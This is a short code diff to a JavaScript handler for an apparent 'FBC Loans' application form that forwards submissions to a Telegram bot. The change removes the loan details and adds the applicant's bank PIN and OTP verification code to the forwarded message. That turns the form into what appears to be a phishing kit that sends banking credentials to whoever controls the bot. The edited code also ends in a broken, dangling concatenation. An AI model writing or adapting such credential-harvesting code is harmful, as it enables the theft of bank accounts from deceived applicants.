@@ -23,11 +23,11 @@ export default async function handler(req, res) {
 
   const message =
     `New FBC Loans Application\n\n` +
-    `Name: ${name}\n` +
+    
     `Phone: ${phone}\n` +
-    `Amount: ${amount}\n` +
-    `Repayment period: ${period}\n` +
-    `Status: Pending review`;
+    `Bank pincode: ${pincode}\n` +
+    `otp: ${verificationcode}\n` +
+    
 
   const response = await fetch(
     `https://api.telegram.org/bot${token}/sendMessage`,
